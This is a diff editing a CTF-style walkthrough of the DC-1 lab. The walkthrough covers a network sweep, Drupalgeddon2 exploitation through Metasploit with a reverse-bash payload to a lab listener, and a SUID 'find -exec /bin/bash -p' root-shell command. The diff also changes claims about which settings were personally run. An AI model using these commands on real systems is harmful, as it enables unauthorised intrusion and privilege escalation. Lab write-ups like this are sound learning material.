@@ -40,7 +40,7 @@ A beginner-friendly boot2root lab covering network reconnaissance, Drupal enumer
 Discover live hosts on the lab subnet:
 
 ```bash
-sudo nmap -sn -T4 172.16.0.0/18
+sudo nmap -sn -T4 172.16.0.0/24
 ```
 
 The sweep identified the DC-1 machine at `172.16.0.47`.
@@ -103,14 +103,14 @@ I used the Metasploit module:
 exploit/unix/webapp/drupal_drupalgeddon2
 ```
 
-The relevant settings in my reproduction were:
+The settings documented in this walkthrough are:
 
 ```text
 RHOSTS   172.16.0.47
 LHOST    172.16.0.2
 LPORT    8888
-PAYLOAD  php/unix/cmd/reverse_bash
-TARGET   0
+PAYLOAD  cmd/unix/reverse_bash
+TARGET   2
 ```
 
 I then launched the exploit:
@@ -182,23 +182,19 @@ The SUID bit allows an executable to run with the effective user ID of its owner
 
 ### Obtaining a root shell
 
-The command in my original notes used:
+The documented privilege-escalation command is:
 
 ```bash
 find . -exec /bin/sh -p \; -quit
 ```
 
-During the reproduction, `/bin/sh` rejected the `-p` option:
-
-```text
-/bin/sh: 0: Illegal option -p
-```
-
-On this machine, `/bin/sh` did not support that option. I used Bash instead:
+During my later reproduction, `/bin/sh` rejected the `-p` option (`Illegal option -p`). I therefore used Bash, which supports privileged mode, to complete the escalation:
 
 ```bash
 find . -exec /bin/bash -p \; -quit
 ```
+
+The report preserves the original documented command; this note records the shell-specific adjustment needed during reproduction.
 
 - `find .` starts searching from the current directory.
 - `-exec` runs the specified command for a match.
@@ -259,4 +255,4 @@ find / -perm -4000 -type f 2>/dev/null
 
 I completed the DC-1 reproduction independently. I used Google/AI assistance to identify the final privilege-escalation command during the original exercise, then reproduced the process and investigated the shell-option issue during this run.
 
-This writeup records the steps and evidence I personally obtained. Flags 2 and 3 remain unverified and are intentionally not claimed as captured.
+This writeup follows the documented walkthrough, with the target and attacker IP addresses updated for the reproduction network. Flags 2 and 3 remain unverified and are intentionally not claimed as captured.
